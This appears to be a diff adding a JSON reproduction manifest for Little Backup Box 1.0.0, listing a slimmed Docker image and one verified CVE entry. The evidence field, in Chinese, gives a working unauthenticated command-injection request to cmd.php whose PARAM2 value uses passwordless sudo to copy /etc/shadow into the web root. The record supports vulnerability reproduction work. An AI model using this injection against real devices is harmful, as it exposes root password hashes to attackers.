@@ -1,0 +1,41 @@
+{
+  "schema": 1,
+  "software": "Little Backup Box",
+  "version": "1.0.0",
+  "image": {
+    "tag": "little-backup-box:1.0.0-w010",
+    "digest": "sha256:583b0c60bccc195279df87c078b19cf38346e3075bf1493ee560ace7bda1f343",
+    "role": "repro",
+    "slimming": {
+      "profile": "repro-rebuild",
+      "before_bytes": 551116147,
+      "after_bytes": 230352448,
+      "methods": [
+        "multi-stage-build",
+        "slim-base:debian-bookworm-slim+distro-apache2+libapache2-mod-php8.2-replaces-php8.2-apache-PHPIZE_DEPS-toolchain",
+        "no-install-recommends+same-layer-apt-lists-doc-man-locale-cleanup",
+        "build-only-python3-configobj-stage",
+        "documentroot-only-little-backup-box"
+      ],
+      "verified_digest": "sha256:583b0c60bccc195279df87c078b19cf38346e3075bf1493ee560ace7bda1f343"
+    },
+    "tar_sha256": "d7360a470f1cdca56ce1ac1b19091bad1e32b24189b90c3657a8672082637761",
+    "tar_bytes": 236345344
+  },
+  "cves": [
+    {
+      "id": "CVE-2026-160872",
+      "title": "CVE-2026-160872 —— Little Backup Box 1.0.0 scripts/cmd.php exec_command() 未认证 PARAM2 命令注入（经 sudo 以 root 执行）（复现报告）",
+      "verdict": "PASS",
+      "evidence": "未认证 GET /cmd.php?CMD=fsck&PARAM2=$(sudo install -m 644 /etc/shadow /var/www/little-backup-box/shadow-proof.txt) 触发 sh -c 双引号内 $() 命令替换，经 www-data 免密 sudo 以 root 复制 /etc/shadow；随后 GET /shadow-proof.txt 200 返回 root: 开头的 shadow 内容；对照：repair 需口令表单、PARAM2=check 免密执行但不写文件、触发前该路径 404",
+      "poc": "poc/cve-2026-160872.py",
+      "verified_on": "sha256:583b0c60bccc195279df87c078b19cf38346e3075bf1493ee560ace7bda1f343",
+      "report": "REPORT-CVE-2026-160872.md",
+      "verified_at": "2026-12-29T17:41:53Z",
+      "nonce": "RV-d5e84e896b7d9b0280c190cf",
+      "pcap": "evidence/CVE-2026-160872.pcap",
+      "pcap_sha256": "ed0cb9984e7a6cd4991450a95b0fed3e5315ee6cf1630bf1be688824b2b2fe0e",
+      "pcap_packets": 188
+    }
+  ]
+}
